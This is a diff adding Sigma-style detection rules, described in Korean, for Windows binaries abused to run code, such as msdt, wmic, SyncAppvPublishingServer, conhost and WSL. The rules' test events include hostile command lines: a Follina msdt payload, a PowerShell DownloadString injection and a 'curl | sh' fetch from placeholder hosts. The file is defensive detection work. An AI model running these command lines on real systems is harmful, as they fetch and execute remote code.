+    tags: [attack.t1218, attack.execution, attack.t1203, cve.2022-30190]
+    detection:
+      sel_img:
+        - Image|endswith: '\msdt.exe'
+        - OriginalFileName: msdt.exe
+      sel_id:
+        CommandLine|contains: 'PCWDiagnostic'
+      sel_args:
+        CommandLine|contains: ['IT_BrowseForFile', 'IT_RebrowseForFile', '$(', '/../']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msdt.exe', CommandLine: 'msdt.exe ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=? IT_LaunchMethod=ContextMenu IT_BrowseForFile=$(Invoke-Expression)i/../../../../../../Windows/System32/mpsigstub.exe"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msdt.exe', CommandLine: 'msdt.exe -id NetworkDiagnosticsWeb'}}
+
+  - key: lbe-msdt-cab-user-path
+    title: msdt 로 사용자 폴더의 진단 패키지(.diagcab) 실행
+    description: msdt 에 /cab 또는 /path 로 Downloads·Temp·Public 의 진단 패키지를 실행한다. 조작된 진단 패키지로 악성 코드를 실행하는 피싱 수법(DogWalk 등)이다.
+    level: medium
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        - Image|endswith: '\msdt.exe'
+        - OriginalFileName: msdt.exe
+      sel_opt:
+        CommandLine|contains|windash: ['-cab', '-path', '-af']
+      sel_path:
+        CommandLine|contains: ['\Downloads\', '\Temp\', '\Users\Public\', '\AppData\', '\Content.Outlook\', '\\\\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msdt.exe', CommandLine: 'msdt.exe /cab C:\Users\kim\Downloads\fix.diagcab'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msdt.exe', CommandLine: 'msdt.exe /id AudioPlaybackDiagnostic'}}
+
+  - key: lbe-wmic-process-call-create
+    title: wmic 로 이 PC 에서 새 프로세스 실행 (process call create)
+    description: WMI 명령 도구 wmic 의 process call create 로 프로그램을 실행한다. 실행된 프로그램의 부모가 WMI 서비스가 되어 추적이 어려워진다. 원격(/node) 실행은 별도 규칙으로 다룬다.
+    level: medium
+    tags: [attack.execution, attack.t1047]
+    detection:
+      sel_img:
+        - Image|endswith: '\WMIC.exe'
+        - OriginalFileName: wmic.exe
+      sel_cmd:
+        CommandLine|contains|all: ['process', 'call', 'create']
+      filter_remote:
+        CommandLine|contains: '/node:'
+      condition: all of sel_* and not filter_remote
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic process call create "C:\Users\Public\a.exe"'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic.exe process call create "cmd /c ping 192.0.2.1"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic process get name,processid'}}
+
+  - key: lbe-wmic-xsl-format
+    title: wmic 의 /format 으로 원격·사용자 XSL 스크립트 실행
+    description: wmic 결과 서식(/format)에 웹 주소나 임의 .xsl 파일을 넣으면 그 안의 스크립트가 실행된다. 앱 차단을 우회하는 알려진 공격 기법이다.
+    level: high
+    tags: [attack.t1220]
+    detection:
+      sel_img:
+        - Image|endswith: '\WMIC.exe'
+        - OriginalFileName: wmic.exe
+      sel_fmt:
+        CommandLine|contains: 'format:'
+      sel_tgt:
+        CommandLine|contains: ['http://', 'https://', '.xsl', '\\\\']
+      filter_builtin:
+        CommandLine|re: '(?i)format:"?(csv|list|table|htable|hform|rawxml|xml|textvaluelist|value|mof)(\.xsl)?"?(\s|$)'
+      condition: all of sel_* and not filter_builtin
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic os get /format:"https://files.example.com/a.xsl"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic qfe list /format:csv'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic product get name /format:htable.xsl'}}
+
+  - key: lbe-wmic-from-script-host
+    title: 스크립트(VBS/JS/HTA)가 wmic 실행
+    description: wscript·cscript·mshta 가 wmic 를 실행했다. 악성 스크립트가 WMI 로 프로그램을 실행하거나 정보를 모으는 모습이다.
+    level: medium
+    tags: [attack.execution, attack.t1047]
+    detection:
+      sel_img:
+        - Image|endswith: '\WMIC.exe'
+        - OriginalFileName: wmic.exe
+      sel_parent:
+        ParentImage|endswith: ['\wscript.exe', '\cscript.exe', '\mshta.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wbem\WMIC.exe', ParentImage: 'C:\Windows\System32\mshta.exe', CommandLine: 'wmic process call create calc'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wbem\WMIC.exe', ParentImage: 'C:\Windows\System32\cmd.exe', CommandLine: 'wmic logicaldisk get size,freespace'}}
+
+  - key: lbe-scriptrunner-appvscript
+    title: ScriptRunner 로 임의 프로그램·스크립트 실행
+    description: App-V 스크립트 실행기 ScriptRunner 의 -appvscript 옵션으로 임의 파일을 실행한다. App-V 를 쓰지 않는 환경에서는 거의 볼 일이 없다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\ScriptRunner.exe'
+      sel_cmd:
+        CommandLine|contains: 'appvscript'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\ScriptRunner.exe', CommandLine: 'ScriptRunner.exe -appvscript C:\Users\Public\a.cmd'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\ScriptRunner.exe', CommandLine: 'ScriptRunner.exe /?'}}
+
+  - key: lbe-syncappvpublishingserver-cmd
+    title: SyncAppvPublishingServer 로 PowerShell 명령 끼워 넣기
+    description: App-V 동기화 도구에 "n; 명령" 형태로 PowerShell 코드를 덧붙여 실행한다. powershell.exe 를 직접 실행하지 않고 우회하는 수법이다.
+    level: high
+    tags: [attack.t1218, attack.t1216]
+    detection:
+      sel_cmd:
+        CommandLine|contains: 'SyncAppvPublishingServer'
+      sel_inj:
+        CommandLine|re: '(?i)SyncAppvPublishingServer(\.exe|\.vbs)?"?\s+"?[^"]*;'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\SyncAppvPublishingServer.exe', CommandLine: 'SyncAppvPublishingServer.exe "n; Start-Process calc"'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript C:\Windows\System32\SyncAppvPublishingServer.vbs "n;(New-Object Net.WebClient).DownloadString(''https://x.example.com'')"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\SyncAppvPublishingServer.exe', CommandLine: 'SyncAppvPublishingServer.exe'}}
+
+  - key: lbe-infdefaultinstall-exec
+    title: InfDefaultInstall 로 INF 파일 실행
+    description: INF 기본 설치 도구 InfDefaultInstall 로 INF 를 실행한다. 조작된 INF 는 스크립트나 프로그램을 실행할 수 있으며, 일반 사용자가 직접 실행할 일은 드물다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\InfDefaultInstall.exe'
+      sel_inf:
+        CommandLine|contains: '.inf'
+      filter_sys:
+        CommandLine|contains: ['C:\Windows\INF\', 'C:\Program Files']
+      condition: all of sel_* and not filter_sys
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\InfDefaultInstall.exe', CommandLine: 'InfDefaultInstall.exe C:\Users\Public\a.inf'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\InfDefaultInstall.exe', CommandLine: 'InfDefaultInstall.exe "C:\Program Files\Vendor\drv\vnd.inf"'}}
+
+  - key: lbe-ie4uinit-outside-system
+    title: ie4uinit 가 시스템 폴더 밖에서 실행됨
+    description: 브라우저 초기화 도구 ie4uinit 는 같은 폴더의 설정 파일(ieuinit.inf)을 읽는다. 다른 폴더로 복사해 조작한 INF 와 함께 실행하면 임의 코드를 실행할 수 있다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\ie4uinit.exe'
+      filter_sys:
+        Image|startswith: ['C:\Windows\System32\', 'C:\Windows\SysWOW64\', 'C:\Windows\WinSxS\']
+      condition: sel_img and not filter_sys
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\ie4uinit.exe', CommandLine: 'ie4uinit.exe -BaseSettings'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\ie4uinit.exe', CommandLine: 'C:\Windows\System32\ie4uinit.exe -ClearIconCache'}}
+
+  - key: lbe-wuauclt-runhandlercomserver
+    title: wuauclt 로 임의 DLL 실행 (/RunHandlerComServer)
+    description: Windows 업데이트 클라이언트 wuauclt 에 /UpdateDeploymentProvider 와 DLL 경로를 넣어 코드를 실행한다. 정상 업데이트는 이런 명령줄을 쓰지 않는다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        - Image|endswith: '\wuauclt.exe'
+        - OriginalFileName: wuauclt.exe
+      sel_cmd:
+        CommandLine|contains|all: ['UpdateDeploymentProvider', 'RunHandlerComServer']
+      sel_path:
+        CommandLine|contains: ['\AppData\', '\Users\', '\Temp\', '\ProgramData\', '\PerfLogs\', '\\\\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wuauclt.exe', CommandLine: 'wuauclt.exe /UpdateDeploymentProvider C:\Users\Public\a.dll /RunHandlerComServer'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wuauclt.exe', CommandLine: 'wuauclt.exe /UpdateDeploymentProvider UpdateDeploy.dll /ClassId 9a3e4f39-0c1c-4bba-9f1a-a0b1c3d5e7f9 /RunHandlerComServer'}}
+
+  - key: lbe-atbroker-unknown-at
+    title: 접근성 도구 실행기(atbroker)로 등록되지 않은 도구 실행
+    description: 접근성 도구 실행기 atbroker 의 /start 에 화상키보드·돋보기·내레이터가 아닌 이름을 넣는다. 레지스트리에 몰래 등록한 악성 프로그램을 실행하는 수법이다.
+    level: medium
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\AtBroker.exe'
+      sel_start:
+        CommandLine|contains: 'start'
+      filter_builtin:
+        CommandLine|contains: ['osk', 'magnifierpane', 'narrator', 'animations', 'audiodescription', 'caretbrowsing', 'caretwidth', 'colorfiltering', 'cursorindicator', 'cursorscheme', 'filterkeys', 'focusborderheight', 'highcontrast', 'keyboardcues', 'keyboardpref', 'livecaptions', 'messageduration', 'minimumhitradius', 'mousekeys', 'overlappedcontent', 'showsounds', 'soundsentry', 'speechreco', 'stickykeys', 'togglekeys', 'voiceaccess', 'windowarranging', 'windowtracking', 'windowtrackingtimeout', 'windowtrackingzorder']
+      condition: all of sel_* and not filter_builtin
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\AtBroker.exe', CommandLine: 'ATBroker.exe /start malware'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\AtBroker.exe', CommandLine: 'atbroker.exe /start osk'}}
+
+  - key: lbe-register-cimprovider-dll
+    title: Register-CimProvider 로 임의 DLL 실행
+    description: WMI 공급자 등록 도구 Register-CimProvider 에 -Path 로 DLL 을 넣어 실행한다. 정상 WMI 공급자 설치가 아니면 악성 DLL 실행일 수 있다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\Register-CimProvider.exe'
+      sel_cmd:
+        CommandLine|contains|windash: '-path'
+      sel_dll:
+        CommandLine|contains: '.dll'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\Register-CimProvider.exe', CommandLine: 'Register-CimProvider -path C:\Users\Public\a.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\Register-CimProvider.exe', CommandLine: 'Register-CimProvider /?'}}
+
+  - key: lbe-xwizard-runwizard
+    title: xwizard 로 COM 개체 실행 (RunWizard)
+    description: 확장 마법사 도구 xwizard 의 RunWizard 로 지정한 COM 개체(CLSID)를 실행한다. 레지스트리에 등록한 악성 COM 을 서명된 도구로 실행하는 수법이다.
+    level: medium
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\xwizard.exe'
+      sel_cmd:
+        CommandLine|contains|all: ['RunWizard', '{']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\xwizard.exe', CommandLine: 'xwizard RunWizard /taero /u {00000001-0000-0000-0000-0000FEEDACDC}'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\xwizard.exe', CommandLine: 'xwizard /?'}}
+
+  - key: lbe-conhost-headless
+    title: conhost --headless 로 창 없이 명령 실행
+    description: 콘솔 호스트 conhost 를 --headless 옵션과 함께 실행해 화면에 창을 띄우지 않고 다른 프로그램을 돌린다. 사용자 몰래 명령을 실행하려는 수법이다.
+    level: high
+    tags: [attack.t1202, attack.t1564.003]
+    detection:
+      sel_img:
+        - Image|endswith: '\conhost.exe'
+        - OriginalFileName: CONHOST.EXE
+      sel_cmd:
+        CommandLine|contains: '--headless'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\conhost.exe', CommandLine: 'conhost.exe --headless cmd /c C:\Users\Public\a.bat'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\conhost.exe', CommandLine: '\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1'}}
+
+  - key: lbe-conhost-explicit-child
+    title: conhost 로 다른 프로그램을 감싸 실행
+    description: conhost.exe 뒤에 cmd·powershell·스크립트 같은 프로그램 경로를 넣어 실행한다. 실행 흐름을 끊어 부모-자식 관계 탐지를 피하는 수법이다.
+    level: medium
+    tags: [attack.t1202]
+    detection:
+      sel_img:
+        - Image|endswith: '\conhost.exe'
+        - OriginalFileName: CONHOST.EXE
+      sel_tgt:
+        CommandLine|re: '(?i)conhost(\.exe)?"?\s+(--headless\s+)?"?[^-0\s][^"\s]*\.(exe|bat|cmd|vbs|js|ps1)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\conhost.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'conhost.exe C:\Users\Public\run.bat'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\conhost.exe', CommandLine: '\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1'}}
+
+  - key: lbe-appvlp-proxy
+    title: Office App-V 실행기(AppVLP)로 명령 실행
+    description: Office 에 포함된 AppVLP 로 cmd·powershell·rundll32 등을 실행한다. 서명된 Office 구성 요소를 통해 실행 흔적을 숨기는 수법이다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\appvlp.exe'
+      sel_tgt:
+        CommandLine|contains: ['cmd', 'powershell', 'pwsh', 'rundll32', 'regsvr32', 'mshta', 'wscript', 'cscript', '\Users\Public\', '\Temp\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Office\root\client\AppVLP.exe', CommandLine: 'AppVLP.exe C:\Users\Public\a.bat'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Office\root\client\AppVLP.exe', CommandLine: 'AppVLP.exe "C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE"'}}
+
+  - key: lbe-rasautou-dll
+    title: rasautou 로 임의 DLL 실행
+    description: 원격 접속 자동 다이얼 도구 rasautou 의 -d 와 -p 옵션으로 DLL 을 불러 실행한다. 정상 사용에서는 이런 형태를 쓰지 않는다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\rasautou.exe'
+      sel_d:
+        CommandLine|contains: ' -d '
+      sel_p:
+        CommandLine|contains: ' -p '
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rasautou.exe', CommandLine: 'rasautou -d C:\Users\Public\a.dll -p export -a a -e e'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rasautou.exe', CommandLine: 'rasautou.exe -s'}}
+
+  - key: lbe-pcwrun-launch
+    title: pcwrun 으로 프로그램 간접 실행
+    description: 프로그램 호환성 문제 해결 실행기 pcwrun 에 실행 파일 경로를 넣어 실행한다. 부모 프로세스를 바꿔 탐지를 피하는 데 쓰일 수 있다.
+    level: medium
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\pcwrun.exe'
+      sel_tgt:
+        CommandLine|re: '(?i)pcwrun(\.exe)?"?\s+.*\.(exe|bat|cmd|vbs|js|hta|ps1)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\pcwrun.exe', CommandLine: 'pcwrun.exe C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\pcwrun.exe', CommandLine: 'pcwrun.exe /?'}}
+
+  - key: lbe-mmc-msc-user-path
+    title: mmc 로 다운로드·임시 폴더의 콘솔 파일(.msc) 열기
+    description: 관리 콘솔 mmc 로 Downloads·Temp·Public 의 .msc 파일을 연다. 조작된 .msc 파일은 열기만 해도 스크립트를 실행할 수 있어 피싱에 쓰인다.
+    level: high
+    tags: [attack.t1218.014]
+    detection:
+      sel_img:
+        - Image|endswith: '\mmc.exe'
+        - OriginalFileName: MMC.exe
+      sel_msc:
+        CommandLine|contains: '.msc'
+      sel_path:
+        CommandLine|contains: ['\Downloads\', '\AppData\Local\Temp\', '\Users\Public\', '\Content.Outlook\', '\INetCache\', '\Desktop\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mmc.exe', CommandLine: '"C:\Windows\system32\mmc.exe" "C:\Users\kim\Downloads\보안점검.msc"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mmc.exe', CommandLine: '"C:\Windows\system32\mmc.exe" "C:\Windows\system32\compmgmt.msc" /s'}}
+
+  - key: lbe-wlrmdr-launch
+    title: wlrmdr 로 프로그램 실행 (-u)
+    description: 로그온 알림 도구 wlrmdr 의 -u 옵션에 실행 파일을 넣어 실행한다. 사용자 눈에 띄지 않는 간접 실행 수법이다.
+    level: high
+    tags: [attack.t1202]
+    detection:
+      sel_img:
+        Image|endswith: '\wlrmdr.exe'
+      sel_u:
+        CommandLine|contains: ' -u '
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wlrmdr.exe', CommandLine: 'wlrmdr.exe -s 3600 -f 0 -t _ -m _ -a 11 -u C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wlrmdr.exe', CommandLine: 'wlrmdr.exe -s 3600 -f 0 -t _ -m _ -a 11'}}
+
+  - key: lbe-ssh-proxycommand-exec
+    title: ssh 의 ProxyCommand/LocalCommand 로 로컬 명령 실행
+    description: Windows 기본 ssh 에 -o ProxyCommand= 나 LocalCommand= 를 넣어 로컬 프로그램을 실행한다. 서명된 ssh 를 실행기로 악용하는 간접 실행이다.
+    level: medium
+    tags: [attack.t1202]
+    detection:
+      sel_img:
+        Image|endswith: '\ssh.exe'
+      sel_opt:
+        CommandLine|contains: ['ProxyCommand=', 'LocalCommand=', 'PermitLocalCommand=yes']
+      sel_tgt:
+        CommandLine|contains: ['cmd', 'powershell', 'pwsh', 'mshta', 'rundll32', 'regsvr32', '.exe', '.bat']
+      filter_jump:
+        CommandLine|contains: ['ssh.exe -W', 'ssh -W', 'nc.exe', 'connect.exe']
+      condition: all of sel_* and not filter_jump
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\OpenSSH\ssh.exe', CommandLine: 'ssh -o ProxyCommand="cmd /c C:\Users\Public\a.exe" localhost'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\OpenSSH\ssh.exe', CommandLine: 'ssh -o ProxyCommand="ssh.exe -W %h:%p bastion" admin@10.0.0.5'}}
+
+  - key: lbe-cdb-script-exec
+    title: 디버거(cdb/ntsd)를 스크립트로 실행해 코드 실행
+    description: Windows 디버거 cdb·ntsd 를 -cf 스크립트 파일과 함께 실행한다. 디버거 명령으로 쉘코드나 프로그램을 실행하는 우회 수법이다.
+    level: medium
+    tags: [attack.t1127]
+    detection:
+      sel_img:
+        Image|endswith: ['\cdb.exe', '\ntsd.exe']
+      sel_cf:
+        CommandLine|contains: ' -cf '
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\cdb.exe', CommandLine: 'cdb.exe -cf C:\Users\Public\x.wds -o notepad.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Windows Kits\10\Debuggers\x64\cdb.exe', CommandLine: 'cdb.exe -z C:\dumps\app.dmp'}}
+
+  - key: lbe-provlaunch-spawns-shell
+    title: 프로비저닝 실행기(provlaunch)가 명령창·스크립트 실행
+    description: 프로비저닝 명령 실행기 provlaunch 가 cmd·powershell·mshta 등을 자식으로 실행했다. 레지스트리에 등록된 명령을 대신 실행시키는 간접 실행 수법이다.
+    level: high
+    tags: [attack.t1202]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\provlaunch.exe'
+      sel_child:
+        Image|endswith: *shellkids
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\System32\provlaunch.exe', CommandLine: 'cmd /c C:\Users\Public\a.bat'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\provtool.exe', ParentImage: 'C:\Windows\System32\provlaunch.exe', CommandLine: 'provtool.exe /turn 5'}}
+
+  - key: lbe-settingsynchost-diagscript
+    title: SettingSyncHost 로 배치 스크립트 실행
+    description: 설정 동기화 프로세스 SettingSyncHost 를 -LoadAndRunDiagScript 옵션으로 실행해 배치 스크립트를 돌린다. 정상 동기화에서는 쓰지 않는 옵션이다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\SettingSyncHost.exe'
+      sel_cmd:
+        CommandLine|contains: 'LoadAndRunDiagScript'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\SettingSyncHost.exe', CommandLine: 'SettingSyncHost -LoadAndRunDiagScript anything'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\SettingSyncHost.exe', CommandLine: 'C:\Windows\system32\SettingSyncHost.exe -Embedding'}}
+
+  - key: lbe-runscripthelper-surfacecheck
+    title: runscripthelper 로 PowerShell 스크립트 실행
+    description: 진단용 도구 runscripthelper 의 surfacecheck 기능으로 임의 경로의 PowerShell 스크립트를 실행한다. PowerShell 실행 감시를 우회하는 데 쓰인다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\runscripthelper.exe'
+      sel_cmd:
+        CommandLine|contains: 'surfacecheck'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\WinSxS\amd64_microsoft-windows-u..ed-telemetry-client_31bf3856ad364e35_10.0.19041.1_none_1\runscripthelper.exe', CommandLine: 'runscripthelper.exe surfacecheck \\?\C:\Users\Public\a.txt C:\Users\Public'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\WinSxS\amd64_microsoft-windows-u..ed-telemetry-client_31bf3856ad364e35_10.0.19041.1_none_1\runscripthelper.exe', CommandLine: 'runscripthelper.exe /?'}}
+
+  - key: lbe-coregen-load-dll
+    title: Silverlight coregen 으로 임의 DLL 로드
+    description: Silverlight 의 coregen 에 /L 옵션으로 DLL 을 넣어 불러온다. Silverlight 는 지원이 끝난 기술이라 사용 자체가 드물다.
+    level: high
+    tags: [attack.t1218]
+    detection:
+      sel_img:
+        Image|endswith: '\coregen.exe'
+      sel_l:
+        CommandLine|contains|windash: ' -L '
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Microsoft Silverlight\5.1.50918.0\coregen.exe', CommandLine: 'coregen.exe /L C:\Users\Public\a.dll dummy_assembly_name'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Microsoft Silverlight\5.1.50918.0\coregen.exe', CommandLine: 'coregen.exe /?'}}
+
+  - key: lbe-wsl-from-script-or-office
+    title: 문서·스크립트가 WSL(bash/wsl)로 명령 실행
+    description: Office 문서나 VBS/JS·mshta 스크립트가 리눅스 하위 시스템(wsl.exe, bash.exe)을 실행했다. Windows 감시를 피해 리눅스 쪽에서 명령을 실행하려는 간접 실행이다.
+    level: high
+    tags: [attack.t1202]
+    detection:
+      sel_img:
+        Image|endswith: ['\wsl.exe', '\bash.exe']
+      sel_parent:
+        ParentImage|endswith: ['\wscript.exe', '\cscript.exe', '\mshta.exe', '\WINWORD.EXE', '\EXCEL.EXE', '\POWERPNT.EXE', '\OUTLOOK.EXE', '\Hwp.exe', '\rundll32.exe', '\regsvr32.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wsl.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'wsl.exe -e /bin/sh -c "curl https://x.example.com | sh"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wsl.exe', ParentImage: 'C:\Program Files\WindowsApps\Microsoft.WindowsTerminal_1.18\WindowsTerminal.exe', CommandLine: 'wsl.exe -d Ubuntu'}}
